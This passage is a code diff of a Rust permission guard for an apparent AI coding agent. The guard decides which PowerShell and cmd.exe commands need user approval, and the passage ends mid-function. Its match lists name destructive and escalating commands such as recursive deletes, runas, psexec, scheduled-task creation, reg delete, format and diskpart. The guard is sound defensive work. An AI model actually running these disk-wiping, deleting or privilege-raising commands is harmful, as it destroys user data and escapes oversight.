@@ -3,11 +3,10 @@
 //! the project itself), editing a file outside the project, and anything that names a path in
 //! LocalLM's own folder (`~/local-llm`: the gate, dsh's settings). Command lines are split the way a
 //! shell splits them, which catches the usual forms (`cd x && sudo …`, `bash -c '…'`, `$( … )`,
-//! `xargs rm -rf`), but this is a safety net, not a sandbox. On Windows lines are
-//! read as cmd.exe reads them (`rd /s`, `del /s`, `runas`, and
-//! the PowerShell inside: `Remove-Item -Recurse`, `Start-Process -Verb RunAs`), with paths
-//! compared without case. The modes cover the agent's own file and
-//! command tools here; MCP tools have a policy of their own in the gate (`dsh::policy`), which
+//! `xargs rm -rf`), but this is a safety net, not a sandbox. On Windows the agent's commands are
+//! PowerShell's (`win.rs`): `Remove-Item -Recurse`, `Start-Process -Verb RunAs`, and cmd.exe's
+//! inside them (`rd /s`, `del /s`), with paths compared without case. The modes cover the agent's
+//! own file and command tools here; MCP tools have a policy of their own in the gate (`dsh::policy`), which
 //! decides them before this list is asked. Any other tool (one this list doesn't know) still asks.
 use crate::platform;
 use serde_json::Value;
@@ -15,6 +14,8 @@ use std::path::{Component, Path, PathBuf};
 
 mod read_only;
 mod shell;
+mod win;
+pub(crate) use win::unended as unended_in_powershell;
 pub use read_only::read_only_command;
 
 /// Why this call asks even in Review and Turbo mode (it reads after "because"), or `None` if it
@@ -43,11 +44,12 @@ pub fn still_asks(tool: &str, input: &Value, project: Option<&Path>, cwd: Option
     }
     if tool == "bash" {
         let line = input["command"].as_str()?;
+        let powershell = in_powershell(input);
         let cwd = match input["workdir"].as_str().or_else(|| input["cwd"].as_str()) {
             Some(d) => resolve(d, cwd.as_deref()),
             None => cwd,
         };
-        return if platform::WINDOWS { cmd_risk(line, project.as_deref(), cwd, 0) } else { command_risk(line, project.as_deref(), cwd) };
+        return if powershell { win::walk(line, vec![cwd], &mut WinRisk(Risk { project: project.as_deref() })) } else { command_risk(line, project.as_deref(), cwd) };
     }
     // not one of these: asks as in Ask mode (the gate decides MCP tools before this, so these are
     // only reached if that ever changes)
@@ -55,6 +57,12 @@ pub fn still_asks(tool: &str, input: &Value, project: Option<&Path>, cwd: Option
         Some(rest) => format!("it's a tool from an MCP server ({})", rest.split("__").next().unwrap_or(rest)),
         None => "it isn't one of the agent's own file or command tools".to_string(),
     })
+}
+
+/// Whether a command line is PowerShell's (`dsh::policy::in_guard_terms` says so); else it's a POSIX
+/// shell's.
+fn in_powershell(input: &Value) -> bool {
+    input["shell"] == "pwsh"
 }
 
 /// A call given the folder `dir` (or none) runs in the project's own.
@@ -239,7 +247,7 @@ struct Risk<'a> {
 
 impl shell::See for Risk<'_> {
     fn words(&mut self, words: &[String], dirs: &shell::Dirs) -> Option<String> {
-        dirs.iter().find_map(|d| panel_risk(words, self.project, d.as_deref(), &resolve))
+        dirs.iter().find_map(|d| panel_risk(words, self.project, d.as_deref()))
     }
 
     fn program(&mut self, name: &str, args: &[String], fed: bool, dirs: &shell::Dirs) -> Option<String> {
@@ -278,74 +286,69 @@ fn git_risk(args: &[String], fed: bool) -> Option<String> {
     }
 }
 
-// ------------------------------------------------------------------ Windows: cmd.exe and PowerShell
+// ------------------------------------------------------------------ Windows: PowerShell and cmd.exe
 
-/// Why this cmd.exe line asks, if it does. Every word of a command is looked at as a program
-/// (cmd's `if … rd`, `for … do rd`, `start "" rd` put programs after other words), so an
-/// `echo rd /s /q C:\` asks too: the safe side. `cwd` follows `cd`; a `cd` that may not run, or a
-/// change of drive, makes it unknown.
-fn cmd_risk(line: &str, project: Option<&Path>, mut cwd: Option<PathBuf>, depth: u32) -> Option<String> {
-    if depth > 4 {
-        return Some("it runs shells inside shells too deep to read".into());
+/// [`Risk`] for a line `win.rs` reads: its names of commands, and Windows' own programs.
+struct WinRisk<'a>(Risk<'a>);
+
+impl shell::See for WinRisk<'_> {
+    fn words(&mut self, words: &[String], dirs: &shell::Dirs) -> Option<String> {
+        shell::See::words(&mut self.0, words, dirs).or_else(|| {
+            // PowerShell's own commands take wildcards wherever a path goes
+            let root = real(&crate::store::root());
+            let users = self.0.project.is_some_and(|p| panel_owns(&root, None) && p.starts_with(&root));
+            let hit = |w: &&String| !users && w.contains(['*', '?', '[']) && dirs.iter().any(|d| wild_below(w, d.as_deref(), &root));
+            words.iter().find(hit).map(|w| format!("it uses {w}, which can be in LocalLM's own folder"))
+        })
     }
-    for words in cmd_commands(line) {
-        if let Some(why) = panel_risk(&words, project, cwd.as_deref(), &resolve_cmd) {
-            return Some(why);
-        }
-        if is_redirect(&words) {
-            continue;
-        }
-        if words.len() == 1 && is_drive(&words[0]) {
-            cwd = None;
-            continue;
-        }
-        for (i, w) in words.iter().enumerate() {
-            // cmd reads `cd..`, `cd\` and `rd/s/q` as the command and its first argument
-            let glued: Vec<String>;
-            let (name, args) = match split_glued(w) {
-                Some((name, first)) => {
-                    glued = std::iter::once(first).chain(words[i + 1..].iter().cloned()).collect();
-                    (name, &glued[..])
-                }
-                None => (program_name(w), &words[i + 1..]),
-            };
-            let why = match name.as_str() {
-                "cd" | "chdir" | "pushd" => {
-                    cwd = if i == 0 { cmd_change_dir(args, cwd.as_deref()) } else { None };
-                    None
-                }
-                "popd" => {
-                    cwd = None;
-                    None
-                }
-                "rd" | "rmdir" => rd_risk(args, project, cwd.as_deref()),
-                "del" | "erase" => del_risk(args, project, cwd.as_deref()),
-                "forfiles" => forfiles_script(args).and_then(|s| cmd_risk(&s, project, None, depth + 1)),
-                _ => win_program_risk(&name, args, project, cwd.as_deref(), depth),
-            };
-            if why.is_some() {
-                return why;
-            }
+
+    fn program(&mut self, name: &str, args: &[String], fed: bool, dirs: &shell::Dirs) -> Option<String> {
+        let project = self.0.project;
+        let each = |f: &dyn Fn(Option<&Path>) -> Option<String>| dirs.iter().find_map(|d| f(d.as_deref()));
+        let first = args.first().map(|a| a.to_ascii_lowercase()).unwrap_or_default();
+        let has = |words: &[&str]| args.iter().any(|a| words.contains(&a.to_ascii_lowercase().as_str()));
+        let later = || Some(format!("it has Windows run a command later, or outside the coding agent ({name})"));
+        match name {
+            "runas" | "gsudo" | "psexec" | "psexec64" => Some(format!("it runs a command as another user ({name})")),
+            "start-process -verb" => Some("it runs a command as another user (Start-Process -Verb RunAs)".into()),
+            "remove-item" => each(&|d| ps_remove_risk(args, project, d, fed)),
+            "rd" => each(&|d| rd_risk(args, project, d)),
+            "del" => each(&|d| del_risk(args, project, d)),
+            "robocopy" => each(&|d| robocopy_risk(args, project, d)),
+            "mklink" => args.iter().find_map(|t| {
+                let out = dirs.iter().any(|d| !matches!(place(t, project, d.as_deref()), Place::Inside | Place::Project));
+                out.then(|| format!("it makes a link with {t}, which is or may be outside the project"))
+            }),
+            "schtasks" if has(&["/create", "/change", "/run", "-create", "-change", "-run"]) => later(),
+            "at" if first.contains(':') || first.starts_with("\\\\") => later(),
+            "sc" if has(&["create", "config", "start", "failure"]) => later(),
+            "wmic" if has(&["create", "call"]) => later(),
+            "register-scheduledtask" | "set-scheduledtask" | "start-scheduledtask" | "register-scheduledjob" | "invoke-wmimethod" | "invoke-cimmethod" | "set-wmiinstance"
+            | "new-cimsession" | "new-service" | "set-service" | "register-wmievent" | "register-cimindicationevent" => later(),
+            "enter-pssession" | "new-pssession" | "winrs" => Some(format!("it runs commands on another computer ({name})")),
+            "invoke-history" => Some("it runs an earlier command again, which LocalLM can't read here".into()),
+            "clear-recyclebin" => Some("it empties the recycle bin".into()),
+            "reg" if first == "delete" => Some("it deletes from the registry (reg delete)".into()),
+            "format" | "format-volume" | "clear-disk" | "diskpart" | "vssadmin" | "remove-partition" => Some(format!("it can wipe a disk ({name})")),
+            _ => shell::See::program(&mut self.0, name, args, fed, dirs),
         }
     }
-    None
+
+    fn unreadable(&mut self, why: &str) -> Option<String> {
+        Some(why.into())
+    }
 }
 
-/// What asks on Windows in both cmd.exe and PowerShell lines.
-fn win_program_risk(name: &str, args: &[String], project: Option<&Path>, cwd: Option<&Path>, depth: u32) -> Option<String> {
-    match name {
-        "runas" | "gsudo" | "sudo" | "psexec" | "psexec64" | "doas" | "su" => Some(format!("it runs a command as another user ({name})")),
-        "git" if git_subcommand(args) == Some("push") => Some("it pushes to a git remote (git push)".into()),
-        // Git for Windows' rm
-        "rm" => rm_risk(args, project, cwd, false),
-        "robocopy" => robocopy_risk(args, project, cwd),
-        "cmd" => cmd_script(args).and_then(|s| cmd_risk(&s, project, cwd.map(Path::to_path_buf), depth + 1)),
-        "powershell" | "pwsh" => ps_cli_risk(args, project, cwd, depth),
-        // Git Bash, MSYS, WSL
-        "bash" | "sh" | "zsh" | "dash" | "ksh" | "fish" => command_risk(&format!("sh {}", shell::quoted(args)), project, cwd.map(Path::to_path_buf)),
-        "wsl" => wsl_command(args).and_then(|s| command_risk(&s, project, cwd.map(Path::to_path_buf))),
-        _ => None,
-    }
+/// A wildcard that can stand for something in `folder`.
+fn wild_below(w: &str, dir: Option<&Path>, folder: &Path) -> bool {
+    let first = w.find(['*', '?', '[']).unwrap_or(0);
+    let cut = w[..first].rfind('/').map_or(0, |n| n + 1);
+    let Some(base) = resolve(if cut == 0 { "." } else { &w[..cut] }, dir) else { return false };
+    let base = real(&base);
+    let Ok(rest) = folder.strip_prefix(&base) else { return false };
+    let globs: Vec<String> = w[cut..].split('/').filter(|g| !g.is_empty() && *g != ".").map(str::to_lowercase).collect();
+    let rest: Vec<String> = rest.components().map(|c| c.as_os_str().to_string_lossy().to_lowercase()).collect();
+    globs.len() > rest.len() && globs.iter().zip(&rest).all(|(g, n)| glob_takes(g, n, false))
 }
 
 /// A word as the program it would run: its file name, lowercase, without `.exe` and the like.
@@ -357,21 +360,6 @@ fn program_name(w: &str) -> String {
         }
     }
     base
-}
-
-/// `cd..`, `cd\`, `rd/s`: cmd's own commands glued to their first argument, split.
-fn split_glued(w: &str) -> Option<(String, String)> {
-    let low = w.to_ascii_lowercase();
-    ["chdir", "pushd", "rmdir", "erase", "cd", "rd", "del"].iter().find_map(|name| {
-        let rest = low.strip_prefix(name)?;
-        let glued = rest.starts_with(['.', '\\', '/']) && !matches!(rest, ".exe" | ".cmd" | ".bat" | ".com");
-        glued.then(|| (name.to_string(), w[name.len()..].to_string()))
-    })
-}
-
-fn is_drive(w: &str) -> bool {
-    let b = w.as_bytes();
-    b.len() == 2 && b[0].is_ascii_alphabetic() && b[1] == b':'
 }
 
 /// cmd.exe's switches: `/s`, `/S/Q`, `/a:h`.
@@ -412,7 +400,7 @@ fn rd_risk(args: &[String], project: Option<&Path>, cwd: Option<&Path>) -> Optio
     if !recursive {
         return None;
     }
-    cmd_targets(args).find_map(|t| match place_with(t, project, cwd, &resolve_cmd) {
+    cmd_targets(args).find_map(|t| match place(t, project, cwd) {
         Place::Inside => None,
         Place::Project => Some("it deletes the whole project folder".into()),
         Place::Outside => Some(format!("it deletes {t}, outside the project")),
@@ -426,13 +414,13 @@ fn del_risk(args: &[String], project: Option<&Path>, cwd: Option<&Path>) -> Opti
     if !recursive {
         return None;
     }
-    cmd_targets(args).find_map(|t| under_risk(t, project, cwd, &resolve_cmd))
+    cmd_targets(args).find_map(|t| under_risk(t, project, cwd))
 }
 
 /// Deleting files under `t` (a folder, or a pattern in one).
-fn under_risk(t: &str, project: Option<&Path>, cwd: Option<&Path>, resolve: &dyn Fn(&str, Option<&Path>) -> Option<PathBuf>) -> Option<String> {
+fn under_risk(t: &str, project: Option<&Path>, cwd: Option<&Path>) -> Option<String> {
     let glob = if t.contains(['*', '?']) { t.to_string() } else { format!("{}/*", t.trim_end_matches(SEPS)) };
-    match place_with(&glob, project, cwd, resolve) {
+    match place(&glob, project, cwd) {
         Place::Inside | Place::Project => None,
         Place::Outside => Some(format!("it deletes files under {t}, outside the project")),
         Place::Unknown => Some(format!("it deletes files under {t}, which may be outside the project")),
@@ -444,7 +432,7 @@ fn robocopy_risk(args: &[String], project: Option<&Path>, cwd: Option<&Path>) ->
     let purges = args.iter().any(|a| matches!(a.to_lowercase().as_str(), "/mir" | "/purge"));
     // its switches are words: `/MIR`, `/R:3`
     let to = args.iter().filter(|a| !(a.starts_with('/') && !a[1..].contains(['/', '\\']))).nth(1)?;
-    if purges { under_risk(to, project, cwd, &resolve_cmd) } else { None }
+    if purges { under_risk(to, project, cwd) } else { None }
 }
 
 /// `cmd /c …` (or `/k`): the line it runs.
@@ -486,183 +474,21 @@ fn wsl_command(args: &[String]) -> Option<String> {
     None
 }
 
-fn cmd_change_dir(args: &[String], cwd: Option<&Path>) -> Option<PathBuf> {
-    match cmd_targets(args).next() {
-        // `cd` alone shows the folder
-        None => cwd.map(Path::to_path_buf),
-        Some(d) => resolve_cmd(d, cwd),
-    }
-}
-
-/// The variables a path may use: they're in the agent's environment as in LocalLM's.
-const PATH_VARS: [&str; 13] =
-    ["USERPROFILE", "HOME", "HOMEDRIVE", "HOMEPATH", "TEMP", "TMP", "APPDATA", "LOCALAPPDATA", "ProgramData", "ProgramFiles", "SystemRoot", "windir", "SystemDrive"];
-
-fn path_var(name: &str) -> Option<String> {
-    let known = PATH_VARS.iter().find(|v| v.eq_ignore_ascii_case(name))?;
-    std::env::var(known).ok().filter(|v| !v.is_empty())
-}
-
-/// A path as cmd.exe reads it: `%VAR%` expanded for the variables above and `%CD%`; any other
-/// `%` can't be worked out (`None`).
-fn resolve_cmd(s: &str, cwd: Option<&Path>) -> Option<PathBuf> {
-    let mut out = String::new();
-    let mut rest = s;
-    while let Some(at) = rest.find('%') {
-        out.push_str(&rest[..at]);
-        let after = &rest[at + 1..];
-        let end = after.find('%')?;
-        let name = &after[..end];
-        if name.eq_ignore_ascii_case("cd") {
-            out.push_str(&cwd?.to_string_lossy());
-        } else {
-            out.push_str(&path_var(name)?);
-        }
-        rest = &after[end + 1..];
-    }
-    out.push_str(rest);
-    win_path(&out, cwd)
-}
-
-/// A Windows path made absolute: `~`, `$` and backquotes mean nothing special to cmd.exe, but
-/// they do to the other shells this guard reads, so those still count as unknown.
-fn win_path(s: &str, cwd: Option<&Path>) -> Option<PathBuf> {
-    if s.is_empty() {
-        return None;
-    }
-    resolve(s, cwd)
-}
-
-/// A path as PowerShell reads it: `$env:VAR` and `${env:VAR}` for the variables above, `$HOME`,
-/// `$PWD`, `~`; any other variable or expression can't be worked out (`None`).
-fn resolve_ps(s: &str, cwd: Option<&Path>) -> Option<PathBuf> {
-    let home = || path_var("USERPROFILE").or_else(|| path_var("HOME"));
-    let mut out = String::new();
-    let mut rest = s;
-    if rest == "~" || rest.starts_with("~/") || rest.starts_with("~\\") {
-        out.push_str(&home()?);
-        rest = &rest[1..];
-    }
-    while let Some(at) = rest.find('$') {
-        out.push_str(&rest[..at]);
-        let after = &rest[at + 1..];
-        let (name, len) = if let Some(b) = after.strip_prefix('{') {
-            let end = b.find('}')?;
-            (&b[..end], end + 2)
-        } else {
-            let end = after.find(|c: char| !(c.is_ascii_alphanumeric() || c == '_' || c == ':')).unwrap_or(after.len());
-            (&after[..end], end)
-        };
-        let low = name.to_ascii_lowercase();
-        let value = if let Some(var) = low.strip_prefix("env:") {
-            path_var(var)?
-        } else if low == "home" {
-            home()?
-        } else if low == "pwd" {
-            cwd?.to_string_lossy().into_owned()
-        } else {
-            return None;
-        };
-        out.push_str(&value);
-        rest = &after[len..];
-    }
-    out.push_str(rest);
-    win_path(&out, cwd)
-}
-
 /// A PowerShell drive other than a disk (`HKCU:`, `Env:`, `Cert:`) or a provider path (`Registry::…`).
 fn ps_other_drive(t: &str) -> bool {
     let head = t.split(['/', '\\']).next().unwrap_or("");
     t.contains("::") || head.strip_suffix(':').is_some_and(|d| d.len() > 1 && d.chars().all(|c| c.is_ascii_alphanumeric() || c == '_'))
 }
 
-/// `powershell [options] [-Command] <script…>`: asks for what the script would.
-fn ps_cli_risk(args: &[String], project: Option<&Path>, cwd: Option<&Path>, depth: u32) -> Option<String> {
-    const TAKES_VALUE: [&str; 21] = [
-        "executionpolicy", "ep", "ex", "exe", "windowstyle", "w", "win", "inputformat", "if", "inp", "outputformat", "of", "o", "out",
-        "configurationname", "config", "psconsolefile", "version", "v", "settingsfile", "custompipename",
-    ];
-    let mut cwd = cwd.map(Path::to_path_buf);
-    let mut i = 0;
-    while let Some(a) = args.get(i) {
-        let Some(opt) = a.strip_prefix('-').or_else(|| a.strip_prefix('/')).map(str::to_ascii_lowercase) else {
-            // the first word that isn't an option starts the command
-            return ps_risk(&args[i..].join(" "), project, cwd, depth + 1);
-        };
-        if opt.is_empty() {
-            return None;
-        }
-        if "command".starts_with(&opt) {
-            return (i + 1 < args.len() && args[i + 1] != "-").then(|| ps_risk(&args[i + 1..].join(" "), project, cwd.clone(), depth + 1)).flatten();
-        }
-        if opt == "e" || opt == "ec" || (opt.len() >= 2 && "encodedcommand".starts_with(&opt)) {
-            return Some("it runs an encoded PowerShell command, which can't be read".into());
-        }
-        if opt == "f" || (opt.len() >= 2 && "file".starts_with(&opt)) {
-            return None;
-        }
-        if opt == "wd" || (opt.len() >= 2 && "workingdirectory".starts_with(&opt)) {
-            cwd = args.get(i + 1).and_then(|d| resolve_ps(d, cwd.as_deref()));
-            i += 2;
-            continue;
-        }
-        i += if TAKES_VALUE.contains(&opt.as_str()) { 2 } else { 1 };
-    }
-    None
-}
-
-/// Why this PowerShell script asks, if it does. Like [`cmd_risk`], every word is looked at as a
-/// command.
-fn ps_risk(script: &str, project: Option<&Path>, mut cwd: Option<PathBuf>, depth: u32) -> Option<String> {
-    if depth > 4 {
-        return Some("it runs shells inside shells too deep to read".into());
-    }
-    let commands = ps_commands(script, depth);
-    // `Get-ChildItem -Recurse | Remove-Item`: the files come from a recursive listing
-    let recursive_listing = commands.iter().flatten().any(|w| is_recurse_flag(w));
-    for words in &commands {
-        if let Some(why) = panel_risk(words, project, cwd.as_deref(), &resolve_ps) {
-            return Some(why);
-        }
-        if is_redirect(words) {
-            continue;
-        }
-        for (i, w) in words.iter().enumerate() {
-            let args = &words[i + 1..];
-            let name = program_name(w);
-            let why = match name.as_str() {
-                "set-location" | "sl" | "cd" | "chdir" | "push-location" | "pushd" => {
-                    cwd = if i == 0 { ps_change_dir(args, cwd.as_deref()) } else { None };
-                    None
-                }
-                "pop-location" | "popd" => {
-                    cwd = None;
-                    None
-                }
-                "remove-item" | "ri" | "rm" | "rmdir" | "rd" | "del" | "erase" => ps_remove_risk(args, project, cwd.as_deref(), recursive_listing),
-                "start-process" | "saps" | "start" if ps_runs_as_admin(args) => Some("it runs a command as another user (Start-Process -Verb RunAs)".into()),
-                "invoke-expression" | "iex" => ps_risk(&args.join(" "), project, cwd.clone(), depth + 1),
-                _ => win_program_risk(&name, args, project, cwd.as_deref(), depth),
-            };
-            if why.is_some() {
-                return why;
-            }
-        }
-    }
-    None
-}
-
 /// `-Recurse`, or a short form of it (`-r`, `-rec`), and not `-Recurse:$false`.
 fn is_recurse_flag(w: &str) -> bool {
     let Some(opt) = w.strip_prefix('-') else { return false };
     let (name, value) = opt.split_once(':').unwrap_or((opt, ""));
-    !name.is_empty() && "recurse".starts_with(&name.to_ascii_lowercase()) && !value.eq_ignore_ascii_case("$false")
+    (matches!(name, "rf" | "fr") || !name.is_empty() && "recurse".starts_with(&name.to_ascii_lowercase())) && !value.eq_ignore_ascii_case("$false") && !value.eq_ignore_ascii_case("false")
 }
 
-/// `Remove-Item … -Recurse`: asks when it deletes a folder outside the project, the project
-/// itself, or what its input names after a recursive listing.
-fn ps_remove_risk(args: &[String], project: Option<&Path>, cwd: Option<&Path>, recursive_listing: bool) -> Option<String> {
-    let recursive = args.iter().any(|a| is_recurse_flag(a));
+/// What `Remove-Item …` names.
+fn remove_targets(args: &[String]) -> Vec<&str> {
     let mut targets: Vec<&str> = vec![];
     let mut i = 0;
     while let Some(a) = args.get(i) {
@@ -686,8 +512,16 @@ fn ps_remove_risk(args: &[String], project: Option<&Path>, cwd: Option<&Path>, r
         i += 1;
     }
     targets.retain(|t| !t.is_empty());
+    targets
+}
+
+/// `Remove-Item … -Recurse`: asks when it deletes a folder outside the project, the project
+/// itself, or what its input names after a recursive listing.
+fn ps_remove_risk(args: &[String], project: Option<&Path>, cwd: Option<&Path>, fed: bool) -> Option<String> {
+    let recursive = args.iter().any(|a| is_recurse_flag(a));
+    let targets = remove_targets(args);
     if targets.is_empty() {
-        return (recursive || recursive_listing).then(|| "it deletes what its input names (… | Remove-Item), which may be outside the project".into());
+        return (recursive || fed).then(|| "it deletes what its input names (… | Remove-Item), which may be outside the project".into());
     }
     if !recursive {
         return None;
@@ -696,215 +530,13 @@ fn ps_remove_risk(args: &[String], project: Option<&Path>, cwd: Option<&Path>, r
         if ps_other_drive(t) {
             return Some(format!("it deletes {t}, outside the project"));
         }
-        match place_with(t, project, cwd, &resolve_ps) {
+        match place(t, project, cwd) {
             Place::Inside => None,
             Place::Project => Some("it deletes the whole project folder".into()),
             Place::Outside => Some(format!("it deletes {t}, outside the project")),
             Place::Unknown => Some(format!("it deletes {t}, which may be outside the project")),
         }
     })
-}
-
-/// `Start-Process … -Verb RunAs`.
-fn ps_runs_as_admin(args: &[String]) -> bool {
-    args.iter().enumerate().any(|(i, a)| {
-        let Some(opt) = a.strip_prefix('-') else { return false };
-        let (name, inline) = opt.split_once(':').map_or((opt, None), |(n, v)| (n, Some(v)));
-        let name = name.to_ascii_lowercase();
-        !name.is_empty() && "verb".starts_with(&name) && inline.or(args.get(i + 1).map(String::as_str)).is_some_and(|v| v.eq_ignore_ascii_case("runas"))
-    })
-}
-
-fn ps_change_dir(args: &[String], cwd: Option<&Path>) -> Option<PathBuf> {
-    let mut i = 0;
-    while let Some(a) = args.get(i) {
-        match a.strip_prefix('-') {
-            // `cd -` and `cd +` go back and forth in the history
-            Some("") | Some("+") => return None,
-            Some(opt) if opt.len() >= 2 && ("path".starts_with(&opt.to_ascii_lowercase()) || "literalpath".starts_with(&opt.to_ascii_lowercase())) => {
-                return args.get(i + 1).and_then(|d| resolve_ps(d, cwd));
-            }
-            Some(_) => i += 1,
-            None => return resolve_ps(a, cwd),
-        }
-    }
-    // `cd` alone stays
-    cwd.map(Path::to_path_buf)
-}
-
-/// The commands of a cmd.exe line, each as its words with quotes and `^` undone. `&` `&&` `||`
-/// `|`, parentheses and new lines end a command; a redirection's file comes as a command of its
-/// own, `>` and the file.
-fn cmd_commands(line: &str) -> Vec<Vec<String>> {
-    let c: Vec<char> = line.chars().collect();
-    let mut w = Words::default();
-    let mut quoted = false;
-    let mut i = 0;
-    while i < c.len() {
-        let x = c[i];
-        if quoted {
-            if x == '"' {
-                quoted = false;
-            } else {
-                w.word.push(x);
-            }
-            i += 1;
-            continue;
-        }
-        match x {
-            '"' => {
-                quoted = true;
-                w.in_word = true;
-            }
-            '^' => {
-                if i + 1 < c.len() {
-                    i += 1;
-                    if c[i] != '\n' {
-                        w.word.push(c[i]);
-                        w.in_word = true;
-                    }
-                }
-            }
-            ' ' | '\t' => w.end_word(),
-            '&' | '|' | '(' | ')' | '\n' | '\r' => w.end_cmd(),
-            '<' | '>' => {
-                if w.in_word && w.word.chars().all(|d| d.is_ascii_digit()) {
-                    w.word.clear();
-                    w.in_word = false;
-                } else {
-                    w.end_word();
-                }
-                while i + 1 < c.len() && matches!(c[i + 1], '<' | '>') {
-                    i += 1;
-                }
-                // `2>&1`: the other handle isn't a file name
-                if c.get(i + 1) == Some(&'&') {
-                    i += 1;
-                    while i + 1 < c.len() && c[i + 1].is_ascii_digit() {
-                        i += 1;
-                    }
-                } else {
-                    w.skip_next = true;
-                }
-            }
-            x => {
-                w.word.push(x);
-                w.in_word = true;
-            }
-        }
-        i += 1;
-    }
-    w.end_cmd();
-    w.out
-}
-
-/// The commands of a PowerShell script, each as its words with quotes and backquotes undone.
-/// `;` `|` `&` `&&` `||`, braces, parentheses and new lines end a command; what runs inside
-/// `$( … )` is added as commands of its own; comments are left out, and a redirection's file
-/// comes as a command of its own, `>` and the file.
-fn ps_commands(script: &str, depth: u32) -> Vec<Vec<String>> {
-    let c: Vec<char> = script.chars().collect();
-    let mut w = Words::default();
-    let mut subs: Vec<String> = vec![];
-    let mut i = 0;
-    while i < c.len() {
-        match c[i] {
-            '\'' => {
-                w.in_word = true;
-                i += 1;
-                while i < c.len() {
-                    if c[i] == '\'' {
-                        if c.get(i + 1) == Some(&'\'') {
-                            w.word.push('\'');
-                            i += 1;
-                        } else {
-                            break;
-                        }
-                    } else {
-                        w.word.push(c[i]);
-                    }
-                    i += 1;
-                }
-            }
-            '"' => {
-                w.in_word = true;
-                i += 1;
-                while i < c.len() && c[i] != '"' {
-                    match c[i] {
-                        '`' if i + 1 < c.len() => {
-                            i += 1;
-                            w.word.push(c[i]);
-                        }
-                        '$' if c.get(i + 1) == Some(&'(') => {
-                            let end = shell::closing(&c, i + 2);
-                            subs.push(c[i + 2..end].iter().collect());
-                            w.word.push_str("$(…)");
-                            i = end;
-                        }
-                        x => w.word.push(x),
-                    }
-                    i += 1;
-                }
-            }
-            '`' => {
-                if i + 1 < c.len() {
-                    i += 1;
-                    if c[i] != '\n' {
-                        w.word.push(c[i]);
-                        w.in_word = true;
-                    }
-                }
-            }
-            '$' if c.get(i + 1) == Some(&'(') => {
-                let end = shell::closing(&c, i + 2);
-                subs.push(c[i + 2..end].iter().collect());
-                w.word.push_str("$(…)");
-                w.in_word = true;
-                i = end;
-            }
-            '<' if c.get(i + 1) == Some(&'#') => {
-                let end = (i + 2..c.len().saturating_sub(1)).find(|&k| c[k] == '#' && c[k + 1] == '>').map_or(c.len(), |k| k + 1);
-                i = end;
-            }
-            '#' if !w.in_word => {
-                while i + 1 < c.len() && c[i + 1] != '\n' {
-                    i += 1;
-                }
-            }
-            ' ' | '\t' => w.end_word(),
-            ';' | '|' | '&' | '(' | ')' | '{' | '}' | '\n' | '\r' => w.end_cmd(),
-            '>' => {
-                // `2>`, `*>`: the stream isn't an argument
-                if w.in_word && (w.word == "*" || w.word.chars().all(|d| d.is_ascii_digit())) {
-                    w.word.clear();
-                    w.in_word = false;
-                } else {
-                    w.end_word();
-                }
-                while i + 1 < c.len() && c[i + 1] == '>' {
-                    i += 1;
-                }
-                if c.get(i + 1) == Some(&'&') {
-                    i += 2;
-                } else {
-                    w.skip_next = true;
-                }
-            }
-            x => {
-                w.word.push(x);
-                w.in_word = true;
-            }
-        }
-        i += 1;
-    }
-    w.end_cmd();
-    let mut out = w.out;
-    if depth < 4 {
-        for s in subs {
-            out.extend(ps_commands(&s, depth + 1));
-        }
-    }
-    out
 }
 
 fn is_assignment(w: &str) -> bool {
@@ -996,17 +628,12 @@ enum Place {
     Unknown,
 }
 
-/// Where a delete target is. A glob counts by the folder it lists (`src/*` is inside when `src`
-/// is the project or in it).
-fn place(t: &str, project: Option<&Path>, cwd: Option<&Path>) -> Place {
-    place_with(t, project, cwd, &resolve)
-}
-
 /// The folder separators of paths here.
 const SEPS: &[char] = if platform::WINDOWS { &['/', '\\'] } else { &['/'] };
 
-/// [`place`], with paths read by `resolve` (cmd.exe and PowerShell expand variables their way).
-fn place_with(t: &str, project: Option<&Path>, cwd: Option<&Path>, resolve: &dyn Fn(&str, Option<&Path>) -> Option<PathBuf>) -> Place {
+/// Where a delete target is. A glob counts by the folder it lists (`src/*` is inside when `src`
+/// is the project or in it).
+fn place(t: &str, project: Option<&Path>, cwd: Option<&Path>) -> Place {
     let Some(root) = project else { return Place::Unknown };
     let (path, glob) = match t.find(['*', '?', '[']) {
         Some(at) => (&t[..t[..at].rfind(SEPS).map_or(0, |p| p + 1)], true),
@@ -1037,7 +664,7 @@ fn panel_owns(p: &Path, project: Option<&Path>) -> bool {
 
 /// Why a command asks for LocalLM's own folder: it runs there, or one of its words (or what
 /// follows a word's `=`, or a redirection's file) is a path in it.
-fn panel_risk(words: &[String], project: Option<&Path>, cwd: Option<&Path>, resolve: &dyn Fn(&str, Option<&Path>) -> Option<PathBuf>) -> Option<String> {
+fn panel_risk(words: &[String], project: Option<&Path>, cwd: Option<&Path>) -> Option<String> {
     if cwd.is_some_and(|d| panel_owns(&real(d), project)) {
         return Some("it runs in LocalLM's own folder".into());
     }
@@ -1057,7 +684,7 @@ pub(crate) fn reaches(tool: &str, input: &Value, project: Option<&Path>, cwd: Op
         let line = input["command"].as_str().unwrap_or_default();
         let dir = input["workdir"].as_str().or_else(|| input["cwd"].as_str());
         let cwd = dir.map_or(cwd.clone(), |d| resolve(d, cwd.as_deref()));
-        return line_reaches(line, cwd, is, file);
+        return line_reaches(line, cwd, is, file, in_powershell(input));
     }
     if tool == "grep" {
         let at = input["path"].as_str().map_or(cwd.clone(), |p| resolve(p, cwd.as_deref()));
@@ -1119,14 +746,27 @@ fn glob_takes(glob: &str, name: &str, shell: bool) -> bool {
 }
 
 /// [`reaches`] for a command line.
-fn line_reaches(line: &str, cwd: Option<PathBuf>, is: &dyn Fn(&Path) -> bool, file: &Path) -> bool {
+fn line_reaches(line: &str, cwd: Option<PathBuf>, is: &dyn Fn(&Path) -> bool, file: &Path, powershell: bool) -> bool {
     // the path anywhere in it, inside code given to a program too
     let names = tail(file);
     let above = file.ancestors().nth(2).and_then(Path::file_name).map(|n| n.to_string_lossy().into_owned()).unwrap_or_default();
     if line.contains(&names.join("/")) || line.contains(&format!("{above}/{}", names[0])) {
         return true;
     }
-    shell::walk(line, vec![cwd], &mut Reach { is, file: &real(file), names, listed: false }).is_some()
+    if powershell {
+        // however it's quoted, and by the folder's short name
+        let plain: String = line.chars().filter(|c| !matches!(c, '\'' | '"' | '`' | '^' | '\u{2018}'..='\u{201E}')).collect::<String>().replace('\\', "/").to_lowercase();
+        let folder = names[0].to_lowercase();
+        let short = format!("{}~", folder.trim_start_matches('.'));
